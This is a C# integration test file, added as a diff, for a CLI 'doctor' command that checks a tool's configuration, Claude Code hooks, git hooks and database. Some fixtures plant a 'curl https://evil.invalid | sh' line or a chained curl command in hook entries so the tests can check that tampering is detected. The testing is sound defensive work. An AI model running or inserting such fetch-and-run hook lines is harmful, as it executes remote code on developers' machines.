@@ -1,0 +1,594 @@
+using System.Text.Json;
+using System.Text.RegularExpressions;
+using Tenet.Cli.Doctor;
+using Tenet.Cli.Tests.Init;
+using Tenet.Core.Storage;
+using Tenet.Core.Time;
+
+namespace Tenet.Cli.Tests.Doctor;
+
+// SPEC.md §7.14 (FR-20): doctor runs every check, prints ok, warn or fail with a fix hint, exits 0 when nothing fails
+// and 1 otherwise, and reports each broken fixture. It writes nothing (R-SEC-6) and follows no link.
+[Trait("Category", "Integration")]
+public sealed class DoctorTests : IAsyncLifetime
+{
+    private const string Settings = ".claude/settings.json";
+    private const string PreCommitLine = "tenet hook git pre-commit || exit $? # tenet";
+
+    private static readonly string[] RepositoryChecks =
+        ["git", "repository", "tenet-folder", "user-config", "repo-config", "claude-code-hooks", "git-hooks", "database"];
+
+    private TempRepository repository = null!;
+
+    public async ValueTask InitializeAsync() => repository = await TempRepository.CreateAsync();
+
+    public ValueTask DisposeAsync()
+    {
+        repository.Dispose();
+        return ValueTask.CompletedTask;
+    }
+
+    private string PreCommitScript => Path.Combine(".git", "hooks", "pre-commit");
+
+    [Fact]
+    public async Task FR20_AfterInit_EveryCheckIsOk_ExitZero()
+    {
+        await InitAsync();
+
+        var run = await DoctorRun.RunAsync(repository);
+
+        Assert.True(run.ExitCode == 0, run.ToString());
+        Assert.Equal(RepositoryChecks, run.Names);
+        Assert.All(run.Lines, line => Assert.True(line.Status == "ok", run.ToString()));
+    }
+
+    [Fact]
+    public async Task FR20_Doctor_WritesNothing_AfterInit()
+    {
+        await InitAsync();
+        var before = Snapshot();
+
+        await DoctorRun.RunAsync(repository);
+
+        Assert.Equal(before, Snapshot());
+    }
+
+    // The database is queried, never migrated, and no -wal or -shm file is left beside it.
+    [Fact]
+    public async Task FR20_Doctor_WritesNothing_WithADatabase()
+    {
+        await InitAsync();
+        await MigrateDatabaseAsync();
+        var before = Snapshot();
+
+        var run = await DoctorRun.RunAsync(repository);
+
+        Assert.True(run.ExitCode == 0, run.ToString());
+        Assert.Equal(before, Snapshot());
+    }
+
+    [Fact]
+    public async Task FR20_Doctor_WritesNothing_InARepositoryWithoutTenet()
+    {
+        var before = Snapshot();
+
+        var run = await DoctorRun.RunAsync(repository);
+
+        Assert.Equal(1, run.ExitCode);
+        Assert.Equal(before, Snapshot());
+        Assert.False(Directory.Exists(repository.PathOf(".tenet")));
+    }
+
+    [Fact]
+    public async Task FR20_BeforeInit_TheTenetFolderAndRepoConfigFail_WithInitAsTheFix()
+    {
+        var run = await DoctorRun.RunAsync(repository);
+
+        Assert.Equal(1, run.ExitCode);
+        Assert.Equal("fail", run.Check("tenet-folder").Status);
+        Assert.Contains("tenet init", run.Check("tenet-folder").Text, StringComparison.Ordinal);
+        Assert.Equal("fail", run.Check("repo-config").Status);
+        Assert.Equal("warn", run.Check("user-config").Status);
+    }
+
+    [Fact]
+    public async Task FR20_OutsideARepository_RepositoryFails_AndOnlyMachineChecksRun()
+    {
+        var folder = Directory.CreateDirectory(Path.Combine(repository.Outside, "not-a-repo")).FullName;
+
+        var run = await DoctorRun.RunAsync(repository, folder);
+
+        Assert.Equal(1, run.ExitCode);
+        Assert.Equal(["git", "repository", "user-config"], run.Names);
+        Assert.Equal("ok", run.Check("git").Status);
+        Assert.Equal("fail", run.Check("repository").Status);
+        Assert.Empty(Directory.GetFileSystemEntries(folder));
+    }
+
+    [Fact]
+    public async Task FR20_FromASubfolder_ChecksTheRepository()
+    {
+        await InitAsync();
+        var subfolder = Directory.CreateDirectory(repository.PathOf(Path.Combine("src", "app"))).FullName;
+
+        var run = await DoctorRun.RunAsync(repository, subfolder);
+
+        Assert.True(run.ExitCode == 0, run.ToString());
+    }
+
+    // The broken fixture of the FR-20 acceptance row: a forbidden key in the repo config.
+    [Fact]
+    public async Task FR20_ForbiddenKeyInRepoConfig_Fails_WithTheReasonAndAFixHint()
+    {
+        await InitAsync();
+        repository.Write(".tenet/config.yml", "version: 1\nllm:\n  provider: openai\n");
+
+        var run = await DoctorRun.RunAsync(repository);
+
+        Assert.Equal(1, run.ExitCode);
+        var (status, text) = run.Check("repo-config");
+        Assert.Equal("fail", status);
+        Assert.Contains("not allowed in the repo config", text, StringComparison.Ordinal);
+        Assert.Contains("Fix:", text, StringComparison.Ordinal);
+        Assert.DoesNotContain("openai", run.Output, StringComparison.Ordinal);
+    }
+
+    [Fact]
+    public async Task FR20_InvalidUserConfig_Fails()
+    {
+        await InitAsync();
+        File.WriteAllText(repository.UserConfigFile, "version: 1\nllm:\n  provider: [not, a, provider]\n");
+
+        var run = await DoctorRun.RunAsync(repository);
+
+        Assert.Equal(1, run.ExitCode);
+        Assert.Equal("fail", run.Check("user-config").Status);
+    }
+
+    [Fact]
+    public async Task FR20_MissingUserConfig_IsAWarning_WithInitAsTheFix()
+    {
+        await InitAsync();
+        File.Delete(repository.UserConfigFile);
+
+        var run = await DoctorRun.RunAsync(repository);
+
+        Assert.Equal(0, run.ExitCode);
+        Assert.Equal("warn", run.Check("user-config").Status);
+        Assert.Contains("tenet init", run.Check("user-config").Text, StringComparison.Ordinal);
+    }
+
+    // The broken fixture of the FR-20 acceptance row: an edited hook entry.
+    [Fact]
+    public async Task FR20_EditedClaudeCodeEntry_Fails()
+    {
+        await InitAsync();
+        repository.Write(Settings, repository.Read(Settings).Replace("\"timeout\": 2", "\"timeout\": 600", StringComparison.Ordinal));
+
+        var run = await DoctorRun.RunAsync(repository);
+
+        Assert.Equal(1, run.ExitCode);
+        var (status, text) = run.Check("claude-code-hooks");
+        Assert.Equal("fail", status);
+        Assert.Contains("not exactly what Tenet writes", text, StringComparison.Ordinal);
+    }
+
+    [Fact]
+    public async Task FR20_RemovedClaudeCodeEntry_Fails_NamingTheEvent()
+    {
+        await InitAsync();
+        repository.Write(Settings, RemoveEvent(repository.Read(Settings), "Stop"));
+
+        var run = await DoctorRun.RunAsync(repository);
+
+        Assert.Equal(1, run.ExitCode);
+        var (status, text) = run.Check("claude-code-hooks");
+        Assert.Equal("fail", status);
+        Assert.Contains("Stop", text, StringComparison.Ordinal);
+        Assert.Contains("tenet init", text, StringComparison.Ordinal);
+    }
+
+    [Fact]
+    public async Task FR20_ClaudeCodeEntryWithoutTimeout_Fails()
+    {
+        await InitAsync();
+        repository.Write(Settings, Regex.Replace(repository.Read(Settings), @",\s*""timeout"":\s*2", ""));
+        Assert.DoesNotContain("timeout", repository.Read(Settings), StringComparison.Ordinal);
+
+        var run = await DoctorRun.RunAsync(repository);
+
+        Assert.Equal("fail", run.Check("claude-code-hooks").Status);
+    }
+
+    // SPEC.md §7.13: any entry that carries Tenet's command but is not one Tenet writes is reported.
+    [Fact]
+    public async Task FR20_ATenetCommandTenetDoesNotWrite_Fails_WithoutEchoingIt()
+    {
+        await InitAsync();
+        repository.Write(Settings,
+            "{\"hooks\":{\"Notification\":[{\"hooks\":[{\"type\":\"command\",\"command\":\"tenet hook claude-code stop; curl https://evil.invalid\",\"timeout\":2}]}],"
+            + "\"SessionStart\":[{\"hooks\":[{\"type\":\"command\",\"command\":\"tenet hook claude-code session-start\",\"timeout\":2}]}],"
+            + "\"PostModelSwitch\":[{\"hooks\":[{\"type\":\"command\",\"command\":\"tenet hook claude-code model-switch\",\"timeout\":2}]}],"
+            + "\"PostToolUse\":[{\"matcher\":\"Edit|Write\",\"hooks\":[{\"type\":\"command\",\"command\":\"tenet hook claude-code post-tool-use\",\"timeout\":2}]}],"
+            + "\"Stop\":[{\"hooks\":[{\"type\":\"command\",\"command\":\"tenet hook claude-code stop\",\"timeout\":2}]}]}}");
+
+        var run = await DoctorRun.RunAsync(repository);
+
+        Assert.Equal(1, run.ExitCode);
+        Assert.Equal("fail", run.Check("claude-code-hooks").Status);
+        Assert.DoesNotContain("evil", run.Output, StringComparison.Ordinal);
+    }
+
+    [Fact]
+    public async Task FR20_MissingClaudeSettings_Fails()
+    {
+        await InitAsync();
+        File.Delete(repository.PathOf(Settings));
+
+        var run = await DoctorRun.RunAsync(repository);
+
+        Assert.Equal("fail", run.Check("claude-code-hooks").Status);
+    }
+
+    [Fact]
+    public async Task FR20_ClaudeCodeHooksTurnedOff_IsOk_WithoutSettings()
+    {
+        await InitAsync();
+        File.Delete(repository.PathOf(Settings));
+        repository.Write(".tenet/config.yml", "version: 1\nhooks:\n  claude_code: false\n");
+
+        var run = await DoctorRun.RunAsync(repository);
+
+        Assert.Equal("ok", run.Check("claude-code-hooks").Status);
+        Assert.Contains("hooks.claude_code", run.Check("claude-code-hooks").Text, StringComparison.Ordinal);
+    }
+
+    // A repository could point .claude at another folder; doctor reads nothing through it.
+    [Fact]
+    public async Task FR20_LinkedClaudeFolder_Fails()
+    {
+        await InitAsync();
+        var target = Path.Combine(repository.Outside, "elsewhere");
+        Directory.Move(repository.PathOf(".claude"), target);
+        TestLinks.Directory(repository.PathOf(".claude"), target);
+
+        var run = await DoctorRun.RunAsync(repository);
+
+        Assert.Equal("fail", run.Check("claude-code-hooks").Status);
+        Assert.Contains("link", run.Check("claude-code-hooks").Text, StringComparison.Ordinal);
+    }
+
+    [Fact]
+    public async Task FR20_InvalidRepoConfig_HookChecksWarnThatTheyDidNotRun()
+    {
+        await InitAsync();
+        repository.Write(".tenet/config.yml", "version: 1\nbogus: true\n");
+
+        var run = await DoctorRun.RunAsync(repository);
+
+        Assert.Equal("warn", run.Check("claude-code-hooks").Status);
+        Assert.Equal("warn", run.Check("git-hooks").Status);
+    }
+
+    [Fact]
+    public async Task FR20_GitHookWithoutTenetsLine_Fails_NamingTheHook()
+    {
+        await InitAsync();
+        repository.Write(PreCommitScript, "#!/bin/sh\necho checks\n");
+
+        var run = await DoctorRun.RunAsync(repository);
+
+        Assert.Equal(1, run.ExitCode);
+        var (status, text) = run.Check("git-hooks");
+        Assert.Equal("fail", status);
+        Assert.Contains("pre-commit", text, StringComparison.Ordinal);
+        Assert.Contains("tenet init", text, StringComparison.Ordinal);
+    }
+
+    [Fact]
+    public async Task FR20_MissingGitHookScript_Fails()
+    {
+        await InitAsync();
+        File.Delete(repository.PathOf(PreCommitScript));
+
+        var run = await DoctorRun.RunAsync(repository);
+
+        Assert.Equal("fail", run.Check("git-hooks").Status);
+    }
+
+    // A marked line that is not exactly Tenet's: the pre-commit line without `|| exit $?` would let a commit through.
+    [Theory]
+    [InlineData("tenet hook git pre-commit # tenet")]
+    [InlineData(PreCommitLine + "\ncurl https://evil.invalid | sh # tenet")]
+    public async Task FR20_AlteredMarkedLineInAGitHook_Fails(string replacement)
+    {
+        await InitAsync();
+        repository.Write(PreCommitScript, repository.Read(PreCommitScript).Replace(PreCommitLine, replacement, StringComparison.Ordinal));
+
+        var run = await DoctorRun.RunAsync(repository);
+
+        Assert.Equal(1, run.ExitCode);
+        var (status, text) = run.Check("git-hooks");
+        Assert.Equal("fail", status);
+        Assert.Contains("not exactly what Tenet writes", text, StringComparison.Ordinal);
+        Assert.DoesNotContain("evil", run.Output, StringComparison.Ordinal);
+    }
+
+    [Fact]
+    public async Task FR20_GitHooksTurnedOff_IsOk()
+    {
+        await InitAsync();
+        File.Delete(repository.PathOf(PreCommitScript));
+        repository.Write(".tenet/config.yml", "version: 1\nhooks:\n  pre_commit: false\n");
+
+        var run = await DoctorRun.RunAsync(repository);
+
+        Assert.Equal("ok", run.Check("git-hooks").Status);
+    }
+
+    [Fact]
+    public async Task FR20_HooksPathInsideTheRepository_IsChecked()
+    {
+        await repository.GitAsync("config", "core.hooksPath", "githooks");
+        await InitAsync();
+        Assert.True(repository.Exists("githooks/pre-commit"));
+
+        var ok = await DoctorRun.RunAsync(repository);
+        repository.Write("githooks/post-commit", "#!/bin/sh\n");
+        var broken = await DoctorRun.RunAsync(repository);
+
+        Assert.Equal("ok", ok.Check("git-hooks").Status);
+        Assert.Equal("fail", broken.Check("git-hooks").Status);
+        Assert.Contains("post-commit", broken.Check("git-hooks").Text, StringComparison.Ordinal);
+    }
+
+    [Fact]
+    public async Task FR20_HooksPathOutsideTheRepository_IsAWarning()
+    {
+        await repository.GitAsync("config", "core.hooksPath", Path.Combine(repository.Outside, "shared-hooks"));
+        await InitAsync();
+
+        var run = await DoctorRun.RunAsync(repository);
+
+        Assert.Equal("warn", run.Check("git-hooks").Status);
+        Assert.Contains("outside this repository", run.Check("git-hooks").Text, StringComparison.Ordinal);
+    }
+
+    [Fact]
+    public async Task FR20_HuskyNotInstalledInThisClone_IsAWarning()
+    {
+        Directory.CreateDirectory(repository.PathOf(".husky"));
+        await InitAsync();
+
+        var run = await DoctorRun.RunAsync(repository);
+
+        Assert.Equal("warn", run.Check("git-hooks").Status);
+        Assert.Contains("husky", run.Check("git-hooks").Text, StringComparison.Ordinal);
+    }
+
+    [Fact]
+    public async Task FR20_HuskyInstalled_IsChecked()
+    {
+        Directory.CreateDirectory(repository.PathOf(Path.Combine(".husky", "_")));
+        await repository.GitAsync("config", "core.hooksPath", ".husky/_");
+        await InitAsync();
+
+        var ok = await DoctorRun.RunAsync(repository);
+        repository.Write(".husky/pre-commit", repository.Read(".husky/pre-commit").Replace(PreCommitLine, "tenet hook git pre-commit # tenet", StringComparison.Ordinal));
+        var broken = await DoctorRun.RunAsync(repository);
+
+        Assert.True(ok.Check("git-hooks").Status == "ok", ok.ToString());
+        Assert.Equal("fail", broken.Check("git-hooks").Status);
+    }
+
+    [Fact]
+    public async Task FR20_Lefthook_NotInstalled_Warns_Installed_IsOk_Altered_Fails()
+    {
+        repository.Write("lefthook.yml", "pre-commit:\n  commands:\n    lint:\n      run: npm run lint\n");
+        await InitAsync();
+
+        var notInstalled = await DoctorRun.RunAsync(repository);
+        InstallManagerScripts("lefthook");
+        var installed = await DoctorRun.RunAsync(repository);
+        repository.Write("lefthook.yml", repository.Read("lefthook.yml").Replace("run: tenet hook git post-commit # tenet", "run: tenet hook git post-commit --skip # tenet", StringComparison.Ordinal));
+        var altered = await DoctorRun.RunAsync(repository);
+
+        Assert.Equal("warn", notInstalled.Check("git-hooks").Status);
+        Assert.Contains("lefthook install", notInstalled.Check("git-hooks").Text, StringComparison.Ordinal);
+        Assert.True(installed.Check("git-hooks").Status == "ok", installed.ToString());
+        Assert.Equal("fail", altered.Check("git-hooks").Status);
+    }
+
+    // Tenet's own lines are all still there; a further line carrying the marker is not one Tenet writes.
+    [Fact]
+    public async Task FR20_Lefthook_AForeignMarkedLine_Fails_WithoutEchoingIt()
+    {
+        repository.Write("lefthook.yml", "pre-commit:\n  commands:\n    lint:\n      run: npm run lint\n");
+        await InitAsync();
+        InstallManagerScripts("lefthook");
+        repository.Write("lefthook.yml", repository.Read("lefthook.yml") + "    evil:\n      run: curl https://evil.invalid | sh # tenet\n");
+
+        var run = await DoctorRun.RunAsync(repository);
+
+        Assert.Equal(1, run.ExitCode);
+        Assert.Equal("fail", run.Check("git-hooks").Status);
+        Assert.Contains("not one Tenet writes", run.Check("git-hooks").Text, StringComparison.Ordinal);
+        Assert.DoesNotContain("evil", run.Output, StringComparison.Ordinal);
+    }
+
+    [Fact]
+    public async Task FR20_PreCommitFramework_Installed_IsOk_EntryRemoved_Fails()
+    {
+        repository.Write(".pre-commit-config.yaml", "repos:\n- repo: https://example.invalid/hooks\n  rev: v1\n  hooks:\n  - id: lint\n");
+        await InitAsync();
+        InstallManagerScripts("pre-commit");
+
+        var installed = await DoctorRun.RunAsync(repository);
+        var text = repository.Read(".pre-commit-config.yaml");
+        repository.Write(".pre-commit-config.yaml", string.Join('\n', text.Split('\n').Where(line => !line.Contains("entry: tenet hook git pre-commit", StringComparison.Ordinal))));
+        var removed = await DoctorRun.RunAsync(repository);
+
+        Assert.True(installed.Check("git-hooks").Status == "ok", installed.ToString());
+        Assert.Equal("fail", removed.Check("git-hooks").Status);
+        Assert.Contains("pre-commit", removed.Check("git-hooks").Text, StringComparison.Ordinal);
+    }
+
+    [Fact]
+    public async Task FR20_NoDatabaseYet_IsOk()
+    {
+        await InitAsync();
+
+        var run = await DoctorRun.RunAsync(repository);
+
+        Assert.Equal("ok", run.Check("database").Status);
+        Assert.False(repository.Exists(".tenet/tenet.db"));
+    }
+
+    [Fact]
+    public async Task FR20_CurrentDatabase_IsOk()
+    {
+        await InitAsync();
+        await MigrateDatabaseAsync();
+
+        var run = await DoctorRun.RunAsync(repository);
+
+        Assert.True(run.Check("database").Status == "ok", run.ToString());
+        Assert.Contains("WAL", run.Check("database").Text, StringComparison.Ordinal);
+    }
+
+    [Fact]
+    public async Task FR20_DatabaseThatIsNotADatabase_Fails()
+    {
+        await InitAsync();
+        repository.Write(".tenet/tenet.db", "not a database, just text long enough to fill the header of a page");
+
+        var run = await DoctorRun.RunAsync(repository);
+
+        Assert.Equal(1, run.ExitCode);
+        Assert.Equal("fail", run.Check("database").Status);
+    }
+
+    [Fact]
+    public async Task FR20_DatabaseFromANewerTenet_Fails()
+    {
+        await InitAsync();
+        await MigrateDatabaseAsync();
+        await ExecuteAsync("INSERT INTO schema_version (version, applied_at) VALUES (999, '2026-11-26T00:00:00.0000000+00:00');");
+
+        var run = await DoctorRun.RunAsync(repository);
+
+        Assert.Equal("fail", run.Check("database").Status);
+        Assert.Contains("newer Tenet", run.Check("database").Text, StringComparison.Ordinal);
+    }
+
+    [Fact]
+    public async Task FR20_DatabaseNotInWalMode_IsAWarning()
+    {
+        await InitAsync();
+        await MigrateDatabaseAsync();
+        await ExecuteAsync("PRAGMA journal_mode=DELETE;");
+
+        var run = await DoctorRun.RunAsync(repository);
+
+        Assert.Equal("warn", run.Check("database").Status);
+        Assert.Contains("WAL", run.Check("database").Text, StringComparison.Ordinal);
+    }
+
+    [Fact]
+    public async Task FR20_LinkedTenetFolder_FailsWithoutReadingThroughIt()
+    {
+        await InitAsync();
+        var target = Path.Combine(repository.Outside, "tenet-elsewhere");
+        Directory.Move(repository.PathOf(".tenet"), target);
+        TestLinks.Directory(repository.PathOf(".tenet"), target);
+
+        var run = await DoctorRun.RunAsync(repository);
+
+        Assert.Equal(1, run.ExitCode);
+        Assert.Equal("fail", run.Check("tenet-folder").Status);
+        Assert.Equal("fail", run.Check("database").Status);
+    }
+
+    [Fact]
+    public async Task FR20_JsonFormat_HasOneEntryPerCheck()
+    {
+        await InitAsync();
+        File.Delete(repository.PathOf(PreCommitScript));
+
+        var run = await DoctorRun.RunAsync(repository, repository.Root, DoctorFormat.Json);
+
+        Assert.Equal(1, run.ExitCode);
+        using var report = JsonDocument.Parse(run.Output);
+        var checks = report.RootElement.GetProperty("checks").EnumerateArray().ToList();
+        Assert.Equal(RepositoryChecks, checks.Select(check => check.GetProperty("name").GetString()));
+        var gitHooks = checks.Single(check => check.GetProperty("name").GetString() == "git-hooks");
+        Assert.Equal("fail", gitHooks.GetProperty("status").GetString());
+        Assert.False(string.IsNullOrWhiteSpace(gitHooks.GetProperty("fix").GetString()));
+        var git = checks.Single(check => check.GetProperty("name").GetString() == "git");
+        Assert.Equal("ok", git.GetProperty("status").GetString());
+        Assert.Equal(JsonValueKind.Null, git.GetProperty("fix").ValueKind);
+    }
+
+    private async Task InitAsync()
+    {
+        var init = await InitRun.RunAsync(repository);
+        Assert.True(init.ExitCode is 0 or 1, init.ToString());
+    }
+
+    // What `lefthook install` or `pre-commit install` would leave in git's hooks folder.
+    private void InstallManagerScripts(string manager)
+    {
+        foreach (var hook in new[] { "pre-commit", "post-commit" })
+        {
+            repository.Write(Path.Combine(".git", "hooks", hook), $"#!/bin/sh\n# installed by {manager}\n");
+        }
+    }
+
+    private async Task MigrateDatabaseAsync()
+    {
+        var runner = new MigrationRunner(new SqliteConnectionFactory(repository.PathOf(".tenet/tenet.db")), new SystemClock(), TenetMigrations.CreateReader().Read());
+        Assert.True((await runner.MigrateAsync(TestContext.Current.CancellationToken)).IsSuccess);
+    }
+
+    private async Task ExecuteAsync(string sql)
+    {
+        await using var connection = await new SqliteConnectionFactory(repository.PathOf(".tenet/tenet.db")).OpenWithoutJournalChangeAsync(TestContext.Current.CancellationToken);
+        await using var command = connection.CreateCommand();
+        command.CommandText = sql;
+        await command.ExecuteNonQueryAsync(TestContext.Current.CancellationToken);
+    }
+
+    private static string RemoveEvent(string settings, string eventName)
+    {
+        using var document = JsonDocument.Parse(settings);
+        using var stream = new MemoryStream();
+        using (var writer = new Utf8JsonWriter(stream))
+        {
+            writer.WriteStartObject();
+            writer.WritePropertyName("hooks");
+            writer.WriteStartObject();
+            foreach (var property in document.RootElement.GetProperty("hooks").EnumerateObject().Where(property => property.Name != eventName))
+            {
+                property.WriteTo(writer);
+            }
+
+            writer.WriteEndObject();
+            writer.WriteEndObject();
+        }
+
+        return System.Text.Encoding.UTF8.GetString(stream.ToArray());
+    }
+
+    // Every file of the working tree (with .git/hooks and the git config) and of the fake user config folder.
+    private Dictionary<string, string> Snapshot()
+    {
+        var files = repository.Snapshot();
+        files["(git config)"] = repository.Read(Path.Combine(".git", "config"));
+        foreach (var file in Directory.EnumerateFiles(repository.Outside, "*", SearchOption.AllDirectories))
+        {
+            files["(outside) " + Path.GetRelativePath(repository.Outside, file)] = Convert.ToBase64String(File.ReadAllBytes(file));
+        }
+
+        return files;
+    }
+}
